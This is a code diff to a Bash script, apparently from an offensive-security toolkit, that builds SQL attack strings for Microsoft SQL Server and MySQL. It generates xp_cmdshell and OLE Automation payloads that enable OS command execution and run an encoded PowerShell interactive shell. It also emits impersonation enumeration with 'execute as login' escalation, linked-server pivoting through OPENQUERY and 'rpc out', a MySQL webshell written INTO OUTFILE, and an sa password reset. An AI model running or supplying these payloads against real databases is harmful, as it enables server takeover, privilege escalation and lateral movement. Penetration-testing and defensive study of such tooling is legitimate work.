@@ -13,6 +13,7 @@ get_mssql_commands() {
     get_mssql_injection
     get_mssql_impersonation
     get_mssql_read_files
+    get_mssql_principal
 
 }
 
@@ -172,6 +173,11 @@ get_mysql_injection() {
     else
         echo  " SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
     fi
+}
+
+get_mssql_injection_cmd_default() {
+    set_powershell_interactive_shell_memory
+    cmd="$(encode_powershell "$cmd")"
 }
 
 copy_file_mysql() {    
@@ -497,18 +503,20 @@ get_postgresql_injection() {
 
 get_mssql_injection() {
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        get_mssql_injection_cmd_default >> $trail_log
     fi
     if [[ -z "$mssql_injection_method" ]]; then
         mssql_injection_method="xp_cmdshell"
     fi
     if [[ "$mssql_injection_method" == "xp_cmdshell" ]]; then
-        echo "EXEC sp_configure 'show advanced options', 1;RECONFIGURE;EXECUTE sp_configure 'xp_cmdshell',1; RECONFIGURE; EXECUTE xp_cmdshell '$cmd' --//"
+        sql_cmd="EXEC sp_configure 'show advanced options', 1;RECONFIGURE;EXECUTE sp_configure 'xp_cmdshell',1; RECONFIGURE; EXECUTE xp_cmdshell '$cmd' --//"
     elif [[ "$mssql_injection_method" == "ole_automation" ]]; then
-        echo "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE; DECLARE @shell INT; EXEC sp_OACreate 'WScript.Shell', @shell OUT; EXEC sp_OAMethod @shell, 'Run', NULL, '$cmd'; --//"
+        sql_cmd="EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE; DECLARE @shell INT; EXEC sp_OACreate 'WScript.Shell', @shell OUT; EXEC sp_OAMethod @shell, 'Run', NULL, '$cmd'; --//"
     else
         echo "Unsupported mssql injection method: $mssql_injection_method"
+        return 1
     fi
+    echo "$sql_cmd"
 }
 
 get_mssql_impersonation() {
@@ -521,6 +529,9 @@ get_mssql_impersonation() {
     fi
     if [[ "$impersonation_type" == "login" ]]; then
         echo "Select distinct b.name from sys.server_permissions a inner join sys.server_principals b on a.grantor_principal_id = b.principal_id where a.permission_name = 'IMPERSONATE';"
+        echo "SELECT pe.state_desc,pe.permission_name,t.name AS target_login,t.is_disabled FROM sys.server_permissions pe JOIN sys.server_principals t ON pe.major_id = t.principal_id WHERE pe.permission_name = 'IMPERSONATE';"
+        echo "SELECT d.name AS database_name,d.is_trustworthy_on,sp.name AS owner_login,IS_SRVROLEMEMBER('sysadmin', sp.name) AS owner_is_sysadmin FROM sys.databases d JOIN sys.server_principals sp ON d.owner_sid = sp.sid;"
+        echo "SELECT grantee.name AS grantee_login,pe.state_desc AS permission_state,pe.permission_name,ISNULL(target.name, 'ALL LOGINS') AS target_login,target.is_disabled AS target_disabled,IS_SRVROLEMEMBER('sysadmin', target.name) AS target_is_sysadmin FROM sys.server_permissions pe JOIN sys.server_principals grantee ON pe.grantee_principal_id = grantee.principal_id LEFT JOIN sys.server_principals target ON pe.major_id = target.principal_id WHERE pe.permission_name IN ('IMPERSONATE', 'IMPERSONATE ANY LOGIN');"
         echo 'select system_user;'
         echo "execute as login = '$impersonate_username';"
         echo 'select system_user;'
@@ -590,6 +601,7 @@ delete_mssql_custom_assembly() {
 
 process_exec_commands() {
     local sql_cmd="$1"
+    local target_sql_linked_server="$2"
     sql_cmd=$(escape_sql_quotes "$sql_cmd")
     local target_sql_exec_location=""
     if [[ ! -z $target_sql_linked_server ]]; then
@@ -612,10 +624,8 @@ double_process_exec_commands() {
     local sql_cmd="$1"
     local linked_out_server="$2"
     local linked_in_server="$3"
-    target_sql_linked_server="$linked_in_server"
-    sql_cmd=$(process_exec_commands "$sql_cmd")
-    target_sql_linked_server="$linked_out_server"
-    sql_cmd=$(process_exec_commands "$sql_cmd")
+    sql_cmd=$(process_exec_commands "$sql_cmd" "$linked_in_server")
+    sql_cmd=$(process_exec_commands "$sql_cmd" "$linked_out_server")
     output_cmd="$sql_cmd"
     echo "$output_cmd"
 }
@@ -624,6 +634,7 @@ double_process_exec_commands() {
 
 process_open_query() {
     local sql_cmd="$1"
+    local target_sql_linked_server="$2"
     if [[ ! -z "$target_sql_linked_server" ]]; then
         get_sql_command_open_query "$target_sql_linked_server" "$sql_cmd"
     else
@@ -635,10 +646,8 @@ double_process_open_query() {
     local sql_cmd="$1"
     local linked_out_server="$2"
     local linked_in_server="$3"
-    target_sql_linked_server="$linked_in_server"
-    sql_cmd=$(process_open_query "$sql_cmd")
-    target_sql_linked_server="$linked_out_server"
-    sql_cmd=$(process_open_query "$sql_cmd")
+    sql_cmd=$(process_open_query "$sql_cmd" "$linked_in_server")
+    sql_cmd=$(process_open_query "$sql_cmd" "$linked_out_server")
     output_cmd="$sql_cmd"
     echo "$output_cmd"
 }
@@ -684,8 +693,10 @@ get_sql_command_open_query() {
     output_cmd=""
     sql_cmd=$(escape_sql_quotes "$sql_cmd")
     sql_cmd=$(minimize_script "$sql_cmd")
-    sql_cmd=$(escape_double_quotes "$sql_cmd")
-    output_cmd+="SELECT * FROM OPENQUERY(\"$target_server\", '$sql_cmd');"
+    if [[ ! -z "$sql_cmd_escape_options" ]] && [[ "$sql_cmd_escape_options" == *"double_quotes"* ]]; then
+        sql_cmd=$(escape_double_quotes "$sql_cmd")
+    fi
+    output_cmd+="SELECT * FROM OPENQUERY([$target_server], '$sql_cmd');"
     echo "$output_cmd"
 
 }
@@ -731,7 +742,7 @@ ALTER LOGIN [sa] WITH PASSWORD = N'$sa_password';"
 
 get_linkedservers_allowed_users() {
 
-echo "SELECT 
+local sql_cmd="SELECT 
     s.name AS LinkedServer,
     s.data_source AS RemoteHost,
     COALESCE(p.name, 'ALL UNMAPPED LOGINS (Default)') AS AllowedLocalLogin,
@@ -745,6 +756,8 @@ LEFT JOIN sys.server_principals p
     ON l.local_principal_id = p.principal_id
 WHERE s.is_linked = 1
 ORDER BY s.name, AllowedLocalLogin;"
+    sql_cmd="$(minimize_script "$sql_cmd")"
+    echo "$sql_cmd"
 
 
 }
@@ -754,9 +767,21 @@ get_enable_rpc_linkedserver() {
         echo "No target SQL linked server specified."
         return 1
     fi
-    echo "
-EXEC master.dbo.sp_serveroption
+    local sql_cmd="EXEC master.dbo.sp_serveroption
     @server = N'$target_sql_linked_server',
     @optname = N'rpc out', 
     @optvalue = N'true';"
+    sql_cmd="$(minimize_script "$sql_cmd")"
+    echo "$sql_cmd"
+}
+
+get_mssql_principal() {
+    local sql_cmd="SELECT  principal_id,
+    name AS login_name,
+    type_desc,
+    is_disabled,
+    create_date
+FROM sys.server_principals" 
+     sql_cmd="$(minimize_script "$sql_cmd")"
+    echo "$sql_cmd"
 }
